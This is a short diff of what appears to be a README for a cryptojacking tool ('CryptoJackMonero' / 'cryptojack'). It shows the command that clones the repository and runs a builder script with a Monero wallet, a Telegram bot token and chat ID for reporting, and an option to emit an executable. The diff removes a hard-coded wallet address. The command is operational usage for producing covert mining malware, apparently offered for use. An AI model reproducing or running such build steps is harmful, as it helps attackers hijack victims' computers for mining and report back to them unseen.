@@ -29,7 +29,7 @@ gh repo clone ZafranYusof/CryptoJackMonero -- --depth 1
 
 ```powershell
 git clone https://github.com/ZafranYusof/cryptojack && cd cryptojack
-python builder.py --wallet 44AFFq5kSiGBoZ4NMDwYtN18obc8AemS33DBLWs3H7otXft3XjrpDtQGv7SqSsaBYBb98uNbr2VBBEt7f2wfn3RVGQBEP3A `
+python builder.py --wallet `
                   --tg-token <BOT_TOKEN> --tg-chat <YOUR_CHAT_ID> `
                   --emit-exe --tag tryout
 ```
